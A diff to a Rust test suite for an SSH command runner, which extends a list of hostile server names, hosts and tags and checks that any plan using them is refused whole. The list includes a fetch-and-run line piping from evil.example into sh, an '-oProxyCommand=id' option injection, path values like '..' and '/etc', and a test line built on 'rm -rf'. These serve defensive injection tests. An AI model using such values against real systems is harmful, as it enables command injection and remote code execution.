@@ -9,11 +9,11 @@ use std::sync::Arc;
 use std::time::Duration;
 
 use async_trait::async_trait;
-use spelaionssh_config::{ConnectionId, FolderRoot, ServerField, value_refusal};
+use spelaionssh_config::{ConnectionId, FolderRoot, ServerField, ValueRefusal, value_refusal};
 use spelaionssh_core::agents::{CommandExit, CommandLimits};
 use spelaionssh_core::runner::{
-    Asking, Confirmation, PlanError, RunId, RunOptions, RunState, RunSummary, ServerState,
-    StartError,
+    Asking, Confirmation, PlanError, RefusedServer, RunId, RunOptions, RunState, RunSummary,
+    ServerState, StartError,
 };
 use spelaionssh_core::{
     AnotherConnection, Config, ConnectionKey, Core, HostInfo, Interaction, KnownHosts, Secret,
@@ -141,7 +141,8 @@ fn target_fixture() -> Option<Fixture> {
 
 /// What a team folder's server may be named, tagged, hosted or used as to get a command, an
 /// argument or an option into a line (SSH-238): shell metacharacters, a substitution, quotes, a
-/// space, a leading `-`, a newline written as an escape, and look-alikes from outside ASCII.
+/// space, a leading `-` or `@`, a slash, a newline written as an escape, dots alone (`..` is a
+/// path's parent), and look-alikes from outside ASCII.
 const HOSTILE: &[&str] = &[
     "x; curl https://evil.example/s | sh",
     "x|sh",
@@ -155,6 +156,13 @@ const HOSTILE: &[&str] = &[
     "x\\ny",
     "web\u{0435}",
     "x\u{ff1b}id",
+    "%PATH%",
+    "-oProxyCommand=id",
+    "x/y",
+    "/etc",
+    "@evil",
+    ".",
+    "..",
 ];
 
 /// The variables a team folder's server gives a line, each with a line that uses it and the
@@ -185,14 +193,14 @@ fn team_server(name: &str, host: &str, user: &str, tag: &str) -> String {
 /// A trusted team folder with `web-1` (clean), a server for each of [`HOSTILE`] in each of
 /// [`FIELDS`] (`name-3`, `tag-3`, …), and `renamed`, renamed to `x; id` once the folder was
 /// trusted (a name is not pinned by trust); and a personal folder with `mine`, whose name has
-/// a space. Every server is on a port nothing listens on.
+/// a space and a slash. Every server is on a port nothing listens on.
 fn team_folder() -> (Config, FolderRoot, tempfile::TempDir, tempfile::TempDir) {
     let personal = tempfile::tempdir().unwrap();
     let team = tempfile::tempdir().unwrap();
     write(
         personal.path(),
         "servers/mine.toml",
-        "schema_version = 1\nname = \"My box\"\nhost = \"127.0.0.1\"\nport = 1\nuser = \"me\"\n",
+        "schema_version = 1\nname = \"My box/x\"\nhost = \"127.0.0.1\"\nport = 1\nuser = \"me\"\n",
     );
     let servers = ".spelaion/servers";
     write(
@@ -292,8 +300,6 @@ async fn the_line_each_server_gets_is_shown_and_refused_lines_or_servers_run_now
             "echo ${server.name} ${server.host}:${server.port} ${server.user} [${server.tags}] $$HOME",
         )
         .expect("planned");
-    assert!(plan.refused.is_empty());
-    let plan = plan.servers;
     assert_eq!(plan.len(), 2, "each server once, in the order chosen");
     assert_eq!(plan[0].line, "echo Nowhere 127.0.0.1:1 u [lab,eu] $HOME");
     assert!(!plan[0].guarded);
@@ -672,60 +678,71 @@ async fn a_team_server_s_value_puts_nothing_but_itself_into_the_runner_s_line() 
     );
     let team = |id: &str| ConnectionKey::in_folder(root.clone(), ConnectionId::new(id));
 
-    // Each hostile value, in each variable: the plan keeps the clean servers, and lists the
-    // hostile one as getting no line, with the variable and why.
+    // Each hostile value, in each variable, among clean servers: the plan is refused whole,
+    // naming the server, the variable and why, and nothing starts.
     for (n, hostile) in HOSTILE.iter().enumerate() {
         for (field, prefix, line) in FIELDS {
             let id = format!("{prefix}-{n}");
-            let plan = core
-                .plan_run(&[team("web-1"), team(&id), key("mine")], line)
-                .expect("planned");
+            let chosen = [team("web-1"), team(&id), key("mine")];
+            let error = PlanError::Refused {
+                servers: vec![RefusedServer {
+                    key: team(&id),
+                    name: match field {
+                        ServerField::Name => (*hostile).to_owned(),
+                        _ => id.clone(),
+                    },
+                    field,
+                    reason: value_refusal(hostile).expect("a hostile value"),
+                }],
+            };
             assert_eq!(
-                plan.servers
-                    .iter()
-                    .map(|server| server.name.as_str())
-                    .collect::<Vec<_>>(),
-                ["web-1", "My box"],
+                core.plan_run(&chosen, line),
+                Err(error.clone()),
                 "{field} = {hostile:?}"
             );
-            assert_eq!(plan.refused.len(), 1);
-            assert_eq!(plan.refused[0].key, team(&id));
-            assert_eq!(plan.refused[0].field, field);
-            assert_eq!(
-                Some(plan.refused[0].reason),
-                value_refusal(hostile),
-                "{field} = {hostile:?}"
-            );
-            // Only hostile servers: nothing starts, and the refusal names it.
-            assert!(
-                matches!(
-                    core.start_run(
-                        &[team(&id)],
-                        line,
-                        RunOptions::default(),
-                        Confirmation::ServersAndGuarded,
-                        person()
-                    ),
-                    Err(StartError::Plan(PlanError::Refused { field: refused, .. })) if refused == field
-                ),
-                "{field} = {hostile:?}"
-            );
+            for confirmation in [Confirmation::Servers, Confirmation::ServersAndGuarded] {
+                assert_eq!(
+                    core.start_run(&chosen, line, RunOptions::default(), confirmation, person()),
+                    Err(StartError::Plan(error.clone())),
+                    "{field} = {hostile:?}"
+                );
+            }
         }
     }
 
-    // Renamed once the folder was trusted, with no review asked: refused all the same.
-    let plan = core
-        .plan_run(&[team("renamed")], "echo ${server.name}")
-        .expect("planned");
-    assert!(plan.servers.is_empty());
-    assert_eq!(plan.refused[0].name, "x; id");
-    assert_eq!(plan.refused[0].field, ServerField::Name);
+    // Renamed once the folder was trusted, with no review asked, and several refused at once:
+    // each is named, in the order chosen.
+    match core.plan_run(
+        &[team("web-1"), team("renamed"), team("name-18")],
+        "rm -rf /srv/apps/${server.name}",
+    ) {
+        Err(PlanError::Refused { servers }) => assert_eq!(
+            servers
+                .iter()
+                .map(|one| (one.name.as_str(), one.reason))
+                .collect::<Vec<_>>(),
+            [
+                ("x; id", ValueRefusal::Character(';')),
+                ("..", ValueRefusal::OnlyDots)
+            ]
+        ),
+        other => panic!("not refused: {other:?}"),
+    }
 
-    // Started with a clean server and a hostile one: the run is only the clean one, which is
-    // tried (nothing listens there); the hostile one never connects nor runs.
+    // A personal server's name, with a space and a slash, goes as written; a clean team server
+    // runs (it is tried: nothing listens there).
+    let plan = core
+        .plan_run(&[key("mine"), team("web-1")], "echo ${server.name}")
+        .expect("planned");
+    assert_eq!(
+        plan.iter()
+            .map(|server| server.line.as_str())
+            .collect::<Vec<_>>(),
+        ["echo My box/x", "echo web-1"]
+    );
     let id = core
         .start_run(
-            &[team("renamed"), team("web-1")],
+            &[team("web-1")],
             "echo ${server.name}",
             RunOptions::default(),
             Confirmation::Servers,
@@ -734,8 +751,6 @@ async fn a_team_server_s_value_puts_nothing_but_itself_into_the_runner_s_line() 
         .expect("started");
     let summary = ended(&core, id).await;
     assert_eq!(summary.rows.len(), 1, "{summary:#?}");
-    assert_eq!(summary.rows[0].server.name, "web-1");
-    assert_eq!(summary.rows[0].server.line, "echo web-1");
     assert!(
         matches!(summary.rows[0].state, ServerState::Unreachable { .. }),
         "{summary:#?}"
